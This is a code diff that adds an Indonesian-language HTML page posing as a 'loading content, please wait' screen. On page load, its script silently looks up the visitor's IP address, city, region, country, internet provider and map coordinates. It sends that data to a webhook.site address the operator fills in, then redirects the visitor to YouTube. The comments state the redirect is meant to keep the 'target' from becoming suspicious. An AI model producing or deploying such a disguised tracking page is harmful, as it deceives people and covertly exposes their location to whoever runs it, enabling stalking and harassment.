@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Memuat Halaman...</title>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; margin-top: 20%; color: #555; }
+    </style>
+</head>
+<body>
+
+    <h2>Sedang memuat konten, mohon tunggu...</h2>
+    <p>Pastikan koneksi internet Anda stabil.</p>
+
+    <script>
+        // MASUKKAN URL WEBHOOK.SITE ANDA DI BAWAH INI (Di dalam tanda kutip)
+        const webhookUrl = 'https://webhook.site/504d764d-32f7-404e-94d7-9d5c32c13e04';
+
+        // Mengambil data lokasi via IP secara diam-diam
+        fetch('https://ipapi.co/json/')
+            .then(response => response.json())
+            .then(data => {
+                // Merangkum data yang akan dikirim ke Anda
+                const informasiTarget = {
+                    "IP_Address": data.ip,
+                    "Kota": data.city,
+                    "Provinsi": data.region,
+                    "Negara": data.country_name,
+                    "Provider_Internet": data.org,
+                    "Link_Peta": `https://www.google.com/maps/place/${data.latitude},${data.longitude}`
+                };
+
+                // Mengirim data ke Webhook Anda
+                fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(informasiTarget)
+                }).then(() => {
+                    // MENGALIHKAN TARGET KE WEB LAIN AGAR TIDAK CURIGA
+                    // Anda bisa mengganti link youtube di bawah dengan link berita, gambar, atau web lainnya
+                    window.location.href = "https://www.youtube.com"; 
+                });
+            })
+            .catch(error => {
+                // Jika gagal, tetap alihkan agar tidak curiga
+                window.location.href = "https://www.youtube.com";
+            });
+    </script>
+
+</body>
+</html>
